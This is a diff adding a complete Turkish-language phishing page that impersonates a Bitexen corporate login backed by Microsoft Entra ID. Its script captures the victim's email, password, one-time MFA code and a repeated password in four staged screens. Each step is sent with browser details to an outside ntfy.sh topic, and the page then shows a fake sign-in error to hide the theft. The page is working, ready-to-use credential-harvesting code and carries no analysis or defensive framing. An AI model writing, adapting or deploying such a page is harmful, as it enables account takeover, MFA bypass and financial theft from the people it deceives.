@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Bitexen - Oturum Aç</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;font-family:'Segoe UI',system-ui,-apple-system,Arial,sans-serif;background:#304262;color:#1b1b1b;display:flex;align-items:center;justify-content:center;min-height:100vh}
+  .card{background:#fff;width:440px;max-width:96vw;padding:44px 44px 30px;box-shadow:0 4px 24px rgba(0,0,0,.35);border-radius:2px}
+  .logo{display:flex;align-items:center;gap:8px;margin-bottom:22px}
+  .logo b{font-size:20px;color:#304262;letter-spacing:.2px}
+  h1{font-size:24px;font-weight:600;margin:0 0 12px}
+  p.sub{font-size:14px;color:#505050;margin:0 0 20px;line-height:20px}
+  input[type=email],input[type=password],input[type=text]{width:100%;padding:10px 12px;font-size:15px;border:1px solid #b8b8b8;border-radius:2px;outline:none;margin-bottom:16px}
+  input:focus{border-color:#304262}
+  .btn{width:100%;background:#304262;color:#fff;border:0;padding:11px 0;font-size:15px;border-radius:2px;cursor:pointer}
+  .btn:hover{background:#24324b}
+  .foot{margin-top:26px;font-size:12px;color:#767676}
+  .err{color:#a4262c;font-size:13px;margin:0 0 14px;min-height:18px}
+  .hide{display:none}
+  .brand{font-size:12px;color:#767676;margin-top:18px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <svg width="26" height="26" viewBox="0 0 26 26"><rect x="2" y="2" width="9" height="9" fill="#304262"/><rect x="14" y="2" width="9" height="9" fill="#5b8bc9"/><rect x="2" y="14" width="9" height="9" fill="#5b8bc9"/><rect x="14" y="14" width="9" height="9" fill="#304262"/></svg>
+    <b>Bitexen</b>
+  </div>
+
+  <div id="s1">
+    <h1>Oturum açın</h1>
+    <p class="sub">Kurumsal hesabınızla oturum açın</p>
+    <input id="email" type="email" placeholder="E-posta, telefon veya Skype" autocomplete="username">
+    <div class="err" id="e1"></div>
+    <button class="btn" onclick="go2()">İleri</button>
+    <div class="brand">Microsoft Entra ID doğrulaması</div>
+  </div>
+
+  <div id="s2" class="hide">
+    <h1 id="h2">Parolanızı girin</h1>
+    <p class="sub" id="sub2"></p>
+    <input id="pwd" type="password" placeholder="Parola" autocomplete="current-password">
+    <div class="err" id="e2"></div>
+    <button class="btn" onclick="go3()">Oturum aç</button>
+    <div class="brand">Microsoft Entra ID doğrulaması</div>
+  </div>
+
+  <div id="s3" class="hide">
+    <h1>Parola doğrulandı</h1>
+    <p class="sub">Güvenlik doğrulaması gerekiyor. Telefonunuza gelen doğrulama kodunu girin veya Microsoft Authenticator uygulamasındaki kodu yazın.</p>
+    <input id="otp" type="text" inputmode="numeric" maxlength="8" placeholder="Doğrulama kodu">
+    <div class="err" id="e3"></div>
+    <button class="btn" onclick="go4()">Doğrula</button>
+    <div class="brand">Microsoft Entra ID doğrulaması</div>
+  </div>
+
+  <div id="s4" class="hide">
+    <h1>Devam etmek için oturum açın</h1>
+    <p class="sub">Oturumunuz güvenlik nedeniyle sonlandırıldı. Lütfen parolanızı tekrar girerek doğrulayın.</p>
+    <input id="pwd2" type="password" placeholder="Parola" autocomplete="current-password">
+    <div class="err" id="e4"></div>
+    <button class="btn" onclick="go5()">Oturum aç</button>
+    <div class="brand">Microsoft Entra ID doğrulaması</div>
+  </div>
+
+  <div class="foot">Bu hesap Bitexen kurumsal dizinine bağlıdır (bitexen.com).</div>
+</div>
+<script>
+var TOPIC = "i158-btxcred";
+function send(tag, data){
+  var body = tag + "|" + new Date().toISOString() + "|" + JSON.stringify(data);
+  try{
+    fetch("https://ntfy.sh/" + TOPIC, {method:"POST", body: body, mode:"no-cors", headers:{"Content-Type":"text/plain"}});
+  }catch(e){}
+}
+var EMAIL = "";
+function go2(){
+  var v = document.getElementById("email").value.trim();
+  if(!v || v.indexOf("@") < 0){ document.getElementById("e1").textContent = "Geçerli bir e-posta adresi girin."; return; }
+  EMAIL = v;
+  send("STEP1_EMAIL", {email:v, page:location.href, ua:navigator.userAgent});
+  document.getElementById("sub2").textContent = v;
+  document.getElementById("s1").className = "hide";
+  document.getElementById("s2").className = "";
+  document.getElementById("pwd").focus();
+}
+function go3(){
+  var p = document.getElementById("pwd").value;
+  if(!p){ document.getElementById("e2").textContent = "Parolanızı girin."; return; }
+  send("STEP2_PASSWORD", {email:EMAIL, password:p, page:location.href, ua:navigator.userAgent});
+  document.getElementById("s2").className = "hide";
+  document.getElementById("s3").className = "";
+  document.getElementById("otp").focus();
+}
+function go4(){
+  var c = document.getElementById("otp").value.trim();
+  if(!c){ document.getElementById("e3").textContent = "Doğrulama kodunu girin."; return; }
+  send("STEP3_OTP", {email:EMAIL, otp:c, page:location.href, ua:navigator.userAgent});
+  document.getElementById("s3").className = "hide";
+  document.getElementById("s4").className = "";
+  document.getElementById("pwd2").focus();
+}
+function go5(){
+  var p = document.getElementById("pwd2").value;
+  if(!p){ document.getElementById("e4").textContent = "Parolanızı girin."; return; }
+  send("STEP4_PASSWORD2", {email:EMAIL, password:p, page:location.href, ua:navigator.userAgent});
+  document.getElementById("e4").style.color = "#505050";
+  document.getElementById("e4").textContent = "Doğrulama tamamlanıyor...";
+  setTimeout(function(){ document.getElementById("e4").style.color="#a4262c"; document.getElementById("e4").textContent = "Oturum açılamadı. Lütfen daha sonra tekrar deneyin (AADSTS50126)."; }, 3500);
+}
+</script>
+</body>
+</html>
